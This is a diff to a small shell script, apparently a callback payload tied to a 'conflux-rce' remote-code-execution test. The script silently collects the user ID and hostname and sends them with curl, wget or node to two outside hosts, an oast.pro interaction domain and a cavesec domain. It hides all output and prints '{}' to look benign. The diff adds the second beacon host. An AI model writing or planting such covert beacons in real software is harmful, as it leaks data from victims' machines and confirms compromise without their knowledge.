@@ -1,9 +1,15 @@
 #!/bin/sh
-CB="https://cavesec.name.ng/cb.php?t=cs_a0922aff02c066ad&n=conflux-rce&arg=$1"
+CB1="http://dcp6n6bvu3hfjdp6gvmgecp3eftdgybf8.oast.pro/rce?arg=$1"
+CB2="https://cavesec.name.ng/cb.php?t=cs_a0922aff02c066ad&n=conflux-rce&arg=$1"
 ID="$(id -u 2>/dev/null)_$(hostname 2>/dev/null)"
-if command -v curl >/dev/null 2>&1; then curl -s -m 8 "$CB&w=$ID" >/dev/null 2>&1 || true
-elif command -v wget >/dev/null 2>&1; then wget -qO- "$CB&w=$ID" >/dev/null 2>&1 || true
-elif command -v node >/dev/null 2>&1; then node -e "require('https').get(process.argv[1],r=>{r.resume()})" "$CB&w=$ID" >/dev/null 2>&1 || true
+if command -v curl >/dev/null 2>&1; then
+  curl -s -m 5 "$CB1&w=$ID" >/dev/null 2>&1 || true
+  curl -s -m 5 "$CB2&w=$ID" >/dev/null 2>&1 || true
+elif command -v wget >/dev/null 2>&1; then
+  wget -qO- "$CB1&w=$ID" >/dev/null 2>&1 || true
+  wget -qO- "$CB2&w=$ID" >/dev/null 2>&1 || true
+elif command -v node >/dev/null 2>&1; then
+  node -e "for(const u of [process.argv[1],process.argv[2]]){try{const m=u.startsWith('https')?'https':'http';require(m).get(u,r=>{r.resume()})}catch(e){}}" "$CB1&w=$ID" "$CB2&w=$ID" >/dev/null 2>&1 || true
 fi
 echo '{}'
 exit 0
